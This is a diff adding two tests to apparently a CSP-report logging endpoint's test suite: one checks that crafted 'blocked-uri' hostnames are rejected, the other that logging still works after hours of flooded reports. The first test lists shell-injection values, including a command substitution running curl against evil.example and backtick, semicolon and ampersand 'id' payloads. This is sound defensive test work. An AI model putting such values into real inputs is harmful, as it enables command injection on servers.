@@ -45,6 +45,12 @@ describe("one report, one line", () => {
     expect(line({ "effective-directive": forged })).toBeNull();
   });
 
+  it("🚨 names no address that a shell would run", () => {
+    for (const host of ["$({curl,-s,evil.example}).x.com", "`id`.x.com", "a;id.x.com", "a&id.x.com", `${"a".repeat(7000)}.com`]) {
+      expect(line({ "blocked-uri": `https://${host}/a` }), host.slice(0, 40)).toBeNull();
+    }
+  });
+
   it("leaves out what is no foreign address; inline script counts while building", () => {
     expect(line({ "blocked-uri": "chrome-extension://abcdef" })).toBeNull();
     expect(line({ "blocked-uri": "data" })).toBeNull();
@@ -101,5 +107,21 @@ describe("POST /api/csp-report", () => {
       await send(JSON.stringify(report({ "blocked-uri": `https://a${n}.example.com` })));
     }
     expect(written).toHaveLength(60);
+  });
+
+  it("🚨 still writes a new line after hundreds of made-up ones, hours later", async () => {
+    vi.useFakeTimers();
+    try {
+      for (let hour = 0; hour < 5; hour++) {
+        for (let n = 0; n < 60; n++) {
+          await send(JSON.stringify(report({ "blocked-uri": `https://h${hour}-${n}.example.com` })));
+        }
+        vi.advanceTimersByTime(61 * 60_000);
+      }
+      await send(JSON.stringify(report({ "blocked-uri": "https://real.example.com" })));
+      expect(written.at(-1)).toContain("https://real.example.com");
+    } finally {
+      vi.useRealTimers();
+    }
   });
 });
